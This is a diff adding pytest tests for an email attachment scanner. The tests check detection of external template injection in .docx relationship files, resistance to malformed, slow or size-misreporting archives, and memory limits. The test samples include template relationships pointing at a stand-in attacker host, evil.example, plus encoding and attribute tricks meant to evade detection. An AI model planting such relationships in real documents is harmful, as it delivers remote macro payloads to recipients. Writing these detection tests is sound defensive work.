@@ -4,8 +4,12 @@ from __future__ import annotations
 
 import hashlib
 import io
+import time
+import tracemalloc
 import zipfile
 from email.message import EmailMessage
+
+import pytest
 
 from threadline.attachments import analyze_attachments
 from threadline.models import BAD, INFO, OK, WARN
@@ -180,3 +184,97 @@ def test_trailing_space_and_dot_extensions_still_flagged():
     res = analyze_attachments([m1, m2], [b1, b2])
     assert res[0].severity == BAD and "Executable" in res[0].title
     assert res[1].severity == BAD and "smuggling" in res[1].title.lower()
+
+
+_OFFICE = "http://schemas.openxmlformats.org/officeDocument/2006/relationships"
+_LINK = f'<Relationship Id="rId4" Type="{_OFFICE}/hyperlink" Target="https://shop.example/" TargetMode="External"/>'
+_TEMPLATE = (f'<Relationship Type="{_OFFICE}/attachedTemplate" Target="https://evil.example/t.dotm" '
+             'TargetMode="External" />')
+
+
+def _with_rels(*rels: str, coding: str = "utf-8", start: str = ""):
+    docx = _make_zip({f"word/_rels/{n}.xml.rels": f"{start}<Relationships>{rel}</Relationships>".encode(coding)
+                      for n, rel in enumerate(rels)})
+    return analyze_attachments(*([part] for part in _att("resume.docx", docx)))[0]
+
+
+@pytest.mark.parametrize("kind", ["hyperlink", "image", "video", "externalLinkPath"])
+def test_an_office_file_with_an_ordinary_link_or_picture_is_fine(kind):
+    link = _LINK.replace("hyperlink", kind)
+    assert _with_rels(link).severity == INFO
+    assert _with_rels(*[link] * 300, link * 3000).severity == INFO
+
+
+@pytest.mark.parametrize("rel", [
+    _TEMPLATE, _LINK + _TEMPLATE, f"<!-- {_LINK} -->{_TEMPLATE}",
+    f"<Relationship TargetMode = 'External' Target = 'HTTP://evil.example/a>b' Type='{_OFFICE}/frame'/>",
+    _TEMPLATE.replace("https:", "&#104;ttps:"), _TEMPLATE.replace("https:", f"&#{'0' * 5000}104;ttps:"),
+    # What another attribute or the text says doesn't count.
+    _TEMPLATE.replace(" />", ' x="/hyperlink" xTarget="a" X\u00b7Type="/hyperlink"/>'),
+    _TEMPLATE.replace(" />", """ xmlns:x="http://x/?Type='/hyperlink'"/>"""),
+    _TEMPLATE.replace(" />", '>Type="/hyperlink"</Relationship>'),
+    _TEMPLATE + "</Relationships> TargetMode",
+])
+def test_an_office_file_that_loads_something_from_the_web_is_flagged(rel):
+    for coding in ("utf-8", "utf-16"):
+        found = _with_rels(rel.replace("evil.example/", "evil.example/\u043c/"), coding=coding)
+        assert (found.severity, found.title) == (BAD, "External template injection")
+    assert _with_rels(*[_LINK] * 60, rel).severity == BAD
+    assert _with_rels(rel.replace("X\u00b7", "\u00e9"), coding="latin-1",
+                      start='<?xml version="1.0" encoding="ISO-8859-1"?>').severity == BAD
+
+
+@pytest.mark.parametrize("rels, start", [
+    (_LINK, '<?xml version="1.0" encoding="x-made-up"?>'), (_LINK, '<?xml version="1.0" encoding="rot13"?>'),
+    ("&t;", "<!DOCTYPE a [<!ENTITY t 'x'>]>"), ("<", ""), (_LINK * 20_000, ""), ("<a>" * 10 + "</a>" * 10, ""),
+])
+def test_an_office_file_we_cant_read_says_so(rels, start):
+    assert _with_rels(rels, start=start).title == "Corrupt or unreadable archive"
+
+
+@pytest.mark.parametrize("method", [zipfile.ZIP_STORED, zipfile.ZIP_DEFLATED, zipfile.ZIP_BZIP2, zipfile.ZIP_LZMA])
+def test_a_damaged_archive_never_stops_a_scan(method):
+    whole = io.BytesIO()
+    with zipfile.ZipFile(whole, "w", method) as file:
+        file.writestr("word/_rels/a.xml.rels", f"<Relationships>{_LINK}</Relationships>")
+    for n in range(len(whole.getvalue())):
+        damaged = bytearray(whole.getvalue())
+        damaged[n] ^= 0xFF
+        assert analyze_attachments(*([part] for part in _att("a.docx", bytes(damaged))))
+
+
+def test_an_office_file_built_to_be_slow_is_read_quickly():
+    started = time.perf_counter()
+    for piece in ('Target="http://"a ', "Target='", "<a>", "<a/>", '<a Target="http://" TargetMode="External" Type="/hyperlink"/>',
+                  "&#104;", "<!--", " "):
+        _with_rels(piece * (500_000 // len(piece)), f'<a b="{piece.replace(chr(34), "").replace("<", "") * 50_000}"/>')
+    assert time.perf_counter() - started < 10
+
+
+@pytest.mark.parametrize("method", [zipfile.ZIP_DEFLATED, zipfile.ZIP_BZIP2, zipfile.ZIP_LZMA])
+def test_a_file_that_lies_about_its_size_isnt_unpacked(method):
+    whole = io.BytesIO()
+    with zipfile.ZipFile(whole, "w", method) as file:
+        file.writestr("word/_rels/a.xml.rels", b" " * 20_000_000)
+    lies = bytearray(whole.getvalue())
+    for size_at in (lies.index(b"PK\x03\x04") + 22, lies.index(b"PK\x01\x02") + 24):
+        lies[size_at:size_at + 4] = (100).to_bytes(4, "little")
+    tracemalloc.start()
+    try:
+        found = analyze_attachments(*([part] for part in _att("a.docx", bytes(lies))))[0]
+        most = tracemalloc.get_traced_memory()[1]
+    finally:
+        tracemalloc.stop()
+    assert found.title == "Corrupt or unreadable archive" and most < 5_000_000
+
+
+def test_office_files_packed_another_way_or_with_thousands_of_lists_arent_read(monkeypatch):
+    opened = []
+    monkeypatch.setattr("threadline.attachments._fetches_from_web", lambda rels: opened.append(rels) or False)
+    odd = io.BytesIO()
+    with zipfile.ZipFile(odd, "w", zipfile.ZIP_LZMA) as file:
+        file.writestr("word/_rels/a.xml.rels", "<a/>")
+    crowd = _make_zip({f"word/_rels/{n}.xml.rels": b"<a/>" for n in range(3000)})
+    for data, most in ((odd.getvalue(), 0), (crowd, 2000)):
+        found = analyze_attachments(*([part] for part in _att("a.docx", data)))[0]
+        assert found.title == "Corrupt or unreadable archive" and len(opened) == most
